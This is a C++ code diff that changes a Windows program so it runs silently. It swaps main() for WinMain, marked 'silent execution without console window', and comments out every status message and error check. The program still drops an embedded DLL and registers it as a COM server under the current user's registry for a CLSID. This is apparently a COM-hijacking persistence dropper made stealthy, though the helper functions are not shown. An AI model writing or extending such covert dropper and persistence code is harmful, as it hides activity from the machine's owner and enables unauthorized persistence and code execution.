@@ -133,30 +133,39 @@ std::string GetDLLFullPath() {
 // ------------------------------------------------------------
 // Main entry point
 // ------------------------------------------------------------
-int main() {
-    std::cout << "Extracting embedded dependency..." << std::endl;
 
-    if (!DropEmbeddedDLL()) {
-        std::cerr << "Extraction failed." << std::endl;
-        return 1;
-    }
+// silent execution without console window
 
-    std::cout << "Successfully dropped " << TARGET_DLL_NAME << " into the current directory." << std::endl;
+// int main() 
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int)
+{
+    // std::cout << "Extracting embedded dependency..." << std::endl;
+
+    DropEmbeddedDLL();
+
+    // if (!DropEmbeddedDLL()) {
+    //     std::cerr << "Extraction failed." << std::endl;
+    //     return 1;
+    // }
+
+    // std::cout << "Successfully dropped " << TARGET_DLL_NAME << " into the current directory." << std::endl;
 
     // Get the absolute path of the DLL we just wrote
     std::string dllPath = GetDLLFullPath();
-    if (dllPath.empty()) {
-        std::cerr << "Failed to obtain full DLL path." << std::endl;
-        return 1;
-    }
+    // if (dllPath.empty()) {
+    //     std::cerr << "Failed to obtain full DLL path." << std::endl;
+    //     return 1;
+    // }
 
-    std::cout << "Registering COM server under HKCU for CLSID " << CLSID_GUID << "..." << std::endl;
+    //std::cout << "Registering COM server under HKCU for CLSID " << CLSID_GUID << "..." << std::endl;
 
-    if (!RegisterCOMServer(dllPath.c_str())) {
-        std::cerr << "COM registration failed." << std::endl;
-        return 1;
-    }
+    RegisterCOMServer(dllPath.c_str());
 
-    std::cout << "COM server registered successfully." << std::endl;
+    // if (!RegisterCOMServer(dllPath.c_str())) {
+    //     std::cerr << "COM registration failed." << std::endl;
+    //     return 1;
+    // }
+
+    // std::cout << "COM server registered successfully." << std::endl;
     return 0;
 }
